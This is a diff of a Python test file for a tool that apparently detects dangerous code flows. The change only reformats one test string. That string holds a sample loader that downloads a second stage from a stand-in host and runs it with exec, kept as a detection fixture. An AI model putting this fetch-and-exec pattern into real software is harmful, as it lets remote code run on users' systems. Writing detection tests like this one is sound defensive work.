@@ -7,7 +7,7 @@ nothing here does any work. They exist so the detection can be regression
 tested, the same way an antivirus keeps a test file.
 
 The point of the exercise is honesty in both directions: what the analysis
-catches, and — at the bottom — what it cannot, which for Python is mostly
+catches, and - at the bottom - what it cannot, which for Python is mostly
 compiled code.
 """
 
@@ -74,11 +74,7 @@ class TestDownloadAndExecute:
     two and executed it."""
 
     def test_remote_code_fetched_then_executed(self):
-        src = (
-            "import requests\n"
-            "stage2 = requests.get('https://cdn.example.invalid/s').text\n"
-            "exec(stage2)\n"
-        )
+        src = "import requests\nstage2 = requests.get('https://cdn.example.invalid/s').text\nexec(stage2)\n"
         assert flows(src) == ["server response -> exec"]
 
     def test_urlopen_read_then_exec(self):
